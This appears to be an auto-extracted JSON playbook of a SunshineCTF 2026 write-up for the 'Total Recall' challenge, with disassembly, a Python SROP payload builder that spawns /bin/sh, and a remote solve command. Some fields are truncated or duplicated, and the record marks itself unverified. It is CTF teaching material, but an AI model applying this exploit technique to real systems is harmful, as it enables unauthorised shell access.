@@ -1,0 +1,234 @@
+{
+  "id": "hax1ng-sunshinectf-2026-49ac73b3343f",
+  "technique_id": "TECH-A83AFAA9F48890EC",
+  "name": "Total Recall",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "rop",
+  "platform": "SunshineCTF 2026",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Python"
+  ],
+  "description": "Can you recall how to get out of this one? nc chal.sunshinectf.games 26003 &nbsp;·&nbsp; file: total_recall",
+  "concept": "Reproduce the documented solution for Total Recall and recover the flag.",
+  "objective": "Reproduce the documented solution for Total Recall and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Initial analysis",
+    "Core concept — SROP (sigreturn-oriented programming)",
+    "Exploitation (see [`solve.py`](./solve.py) / [`solve_remote.py`](./solve_remote.py))",
+    "Flag retrieval"
+  ],
+  "flag_method": {
+    "method": "strace confirms the intended sequence — reads of 24, 664, 15, then rt_sigreturn() = 59, then execve(\"/bin/sh\", NULL, NULL):",
+    "location": "Flag retrieval",
+    "format": "sun{...}"
+  },
+  "lessons_learned": [
+    "A stack leak + overflow + a single syscall gadget is enough for SROP, even with no",
+    "read() returning its count in rax is a classic way to set rax = 15 for",
+    "Static + no-PIE means fixed syscall/gadget addresses; the runtime leak supplies the one"
+  ],
+  "source": {
+    "repository": "hax1ng/SunshineCTF-2026",
+    "url": "https://github.com/hax1ng/SunshineCTF-2026/blob/f0ff67fee71c2224b2bd50ceef0e3c3a62e20620/pwn/total-recall/README.md",
+    "author": "hax1ng",
+    "license": "not stated",
+    "path": "pwn/total-recall/README.md",
+    "commit": "f0ff67fee71c2224b2bd50ceef0e3c3a62e20620",
+    "retrieved_at": "2026-11-25T15:25:30.781689+00:00",
+    "content_sha256": "caf8b59d8ffebd9c81d5ba67b21a29529be08c7df17dbed8cfd778a7177bd22e",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "393e1ec09d64ac61deb2956a633fecaafed1efa48fac90cb89b25ed282db3593",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 2,
+      "passed": 1,
+      "failed": 1,
+      "skipped": 1,
+      "failures": [
+        {
+          "step": 4,
+          "kind": "bash",
+          "error": "bash: line 3: `<REDACTED_FLAG>'"
+        }
+      ]
+    },
+    "extractor_version": "2",
+    "source_urls": [
+      "https://github.com/hax1ng/SunshineCTF-2026/blob/f0ff67fee71c2224b2bd50ceef0e3c3a62e20620/pwn/total-recall/README.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/hax1ng/SunshineCTF-2026/blob/f0ff67fee71c2224b2bd50ceef0e3c3a62e20620/pwn/total-recall/README.md"
+  ],
+  "source_repository": "hax1ng/SunshineCTF-2026",
+  "author": "hax1ng",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/2 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-25T15:25:30.781762+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/2 snippets parsed; none executed.",
+  "when": {
+    "signals": [
+      "Total Recall",
+      "rop",
+      "SunshineCTF 2026"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "initial-analysis",
+      "phase": "analysis",
+      "title": "Initial analysis",
+      "action": "total_recall is tiny: ~100 bytes of code, statically linked, stripped, not PIE. It makes a few raw syscalls and exits — there's no libc to borrow system//bin/sh from. The program hands us a stack address (call it L), then the second read accepts up to 1024 bytes starting only 0x80 below its saved return address — so 128 filler bytes 8 bytes overwrite the return address. Checking /proc//maps shows the stack is rw-p: NX, so plain shellcode on the stack won't execute.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "leak_and_read:\n    push rsp\n    mov rsi, rsp\n    mov rdi, 1\n    mov rdx, 8\n    mov rax, 1\n    syscall                 ; write(1, rsp, 8)  -> leaks a stack address\n    pop rax\n    lea rsi, [rsp-0x40]\n    mov rax, 0\n    mov rdx, 0x18\n    syscall                 ; read(0, rsp-0x40, 24)   (too small to reach ret)\n    ret\n\nbig_read:                   ; 0x40104f\n    lea rsi, [rsp-0x80]\n    mov rdx, 0x400\n    mov rax, 0\n    syscall                 ; read(0, rsp-0x80, 1024)  <-- overflow\n    ret",
+      "language": "asm",
+      "tool": "",
+      "expected": "return address — so 128 filler bytes 8 bytes overwrite the return address.",
+      "next_step": "Core concept — SROP (sigreturn-oriented programming)",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "core-concept-srop-sigreturn-oriented-programming",
+      "phase": "analysis",
+      "title": "Core concept — SROP (sigreturn-oriented programming)",
+      "action": "With almost no gadgets and a non-executable stack, the move is SROP. rt_sigreturn (rax = 15) restores the *entire* CPU register set from a frame on the stack. If we put a fake signal frame there, the kernel loads *our* registers. How to get rax = 15? read() returns the number of bytes read in rax. The binary has a syscall instruction at 0x401014. So: Overflow big_read's return into 0x40104f (call big_read *again*) then 0x401014 (the syscall gadget). Send exactly 15 bytes to that second read → ra\n\nDocumented artifact:\nrax = 59 (execve)   rdi = &\"/bin/sh\"   rsi = 0   rdx = 0   rip = 0x401014",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "return (rax = 15) restores the *entire* CPU register set from a frame on the stack.",
+      "next_step": "Exploitation (see [`solve.py`](./solve.py) / [`solve_remote.py`](./solve_remote.py))",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploitation-see-solve-py-solve-py-solve-remote-py-solve-remote-py",
+      "phase": "exploitation",
+      "title": "Exploitation (see [`solve.py`](./solve.py) / [`solve_remote.py`](./solve_remote.py))",
+      "action": "The leaked L makes every pointer in the frame computable: Send the 664-byte overflow, pause, then send exactly 15 bytes for the second read (the pause stops the first read(1024) from swallowing both).",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "def build_payload(leak):\n    frame_addr = leak + 16\n    path_addr  = frame_addr + 0x200\n    frame = bytearray(0x200)\n    regs = {0x68: path_addr, 0x70: 0, 0x88: 0, 0x90: 59,      # rdi, rsi, rdx, rax\n            0xa0: frame_addr + 0x200, 0xa8: 0x401014,          # rsp, rip\n            0xb0: 0x202, 0xb8: 0x33}                           # eflags, cs\n    for off, val in regs.items():\n        frame[off:off+8] = struct.pack('<Q', val)\n    return (b'A'*0x80\n            + struct.pack('<Q', 0x40104f)    # return into big_read again\n            + struct.pack('<Q', 0x401014)    # syscall gadget (rt_sigreturn)\n            + frame + b'/bin/sh\\0')",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Flag retrieval",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "flag-retrieval",
+      "phase": "flag_recovery",
+      "title": "Flag retrieval",
+      "action": "strace confirms the intended sequence — reads of 24, 664, 15, then rt_sigreturn() = 59, then execve(\"/bin/sh\", NULL, NULL):",
+      "purpose": "",
+      "precondition": "",
+      "command": "python3 solve_remote.py           # chal.sunshinectf.games:26003\n[+] Stack leak: 0x7fff...\n<REDACTED_FLAG>",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "initial-analysis",
+      "phase": "analysis",
+      "title": "Initial analysis",
+      "action": "total_recall is tiny: ~100 bytes of code, statically linked, stripped, not PIE. It makes a few raw syscalls and exits — there's no libc to borrow system//bin/sh from. The program hands us a stack address (call it L), then the second read accepts up to 1024 bytes starting only 0x80 below its saved return address — so 128 filler bytes 8 bytes overwrite the return address. Checking /proc//maps shows the stack is rw-p: NX, so plain shellcode on the stack won't execute.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "leak_and_read:\n    push rsp\n    mov rsi, rsp\n    mov rdi, 1\n    mov rdx, 8\n    mov rax, 1\n    syscall                 ; write(1, rsp, 8)  -> leaks a stack address\n    pop rax\n    lea rsi, [rsp-0x40]\n    mov rax, 0\n    mov rdx, 0x18\n    syscall                 ; read(0, rsp-0x40, 24)   (too small to reach ret)\n    ret\n\nbig_read:                   ; 0x40104f\n    lea rsi, [rsp-0x80]\n    mov rdx, 0x400\n    mov rax, 0\n    syscall                 ; read(0, rsp-0x80, 1024)  <-- overflow\n    ret",
+      "language": "asm",
+      "tool": "",
+      "expected": "return address — so 128 filler bytes 8 bytes overwrite the return address.",
+      "next_step": "Core concept — SROP (sigreturn-oriented programming)",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "core-concept-srop-sigreturn-oriented-programming",
+      "phase": "analysis",
+      "title": "Core concept — SROP (sigreturn-oriented programming)",
+      "action": "With almost no gadgets and a non-executable stack, the move is SROP. rt_sigreturn (rax = 15) restores the *entire* CPU register set from a frame on the stack. If we put a fake signal frame there, the kernel loads *our* registers. How to get rax = 15? read() returns the number of bytes read in rax. The binary has a syscall instruction at 0x401014. So: Overflow big_read's return into 0x40104f (call big_read *again*) then 0x401014 (the syscall gadget). Send exactly 15 bytes to that second read → ra\n\nDocumented artifact:\nrax = 59 (execve)   rdi = &\"/bin/sh\"   rsi = 0   rdx = 0   rip = 0x401014",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "return (rax = 15) restores the *entire* CPU register set from a frame on the stack.",
+      "next_step": "Exploitation (see [`solve.py`](./solve.py) / [`solve_remote.py`](./solve_remote.py))",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploitation-see-solve-py-solve-py-solve-remote-py-solve-remote-py",
+      "phase": "exploitation",
+      "title": "Exploitation (see [`solve.py`](./solve.py) / [`solve_remote.py`](./solve_remote.py))",
+      "action": "The leaked L makes every pointer in the frame computable: Send the 664-byte overflow, pause, then send exactly 15 bytes for the second read (the pause stops the first read(1024) from swallowing both).",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "def build_payload(leak):\n    frame_addr = leak + 16\n    path_addr  = frame_addr + 0x200\n    frame = bytearray(0x200)\n    regs = {0x68: path_addr, 0x70: 0, 0x88: 0, 0x90: 59,      # rdi, rsi, rdx, rax\n            0xa0: frame_addr + 0x200, 0xa8: 0x401014,          # rsp, rip\n            0xb0: 0x202, 0xb8: 0x33}                           # eflags, cs\n    for off, val in regs.items():\n        frame[off:off+8] = struct.pack('<Q', val)\n    return (b'A'*0x80\n            + struct.pack('<Q', 0x40104f)    # return into big_read again\n            + struct.pack('<Q', 0x401014)    # syscall gadget (rt_sigreturn)\n            + frame + b'/bin/sh\\0')",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Flag retrieval",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "flag-retrieval",
+      "phase": "flag_recovery",
+      "title": "Flag retrieval",
+      "action": "strace confirms the intended sequence — reads of 24, 664, 15, then rt_sigreturn() = 59, then execve(\"/bin/sh\", NULL, NULL):",
+      "purpose": "",
+      "precondition": "",
+      "command": "python3 solve_remote.py           # chal.sunshinectf.games:26003\n[+] Stack leak: 0x7fff...\n<REDACTED_FLAG>",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "netcat",
+    "python",
+    "file",
+    "strace"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-25T15:25:30.843776+00:00",
+  "updated_at": "2026-11-25T16:19:43.735559+00:00"
+}
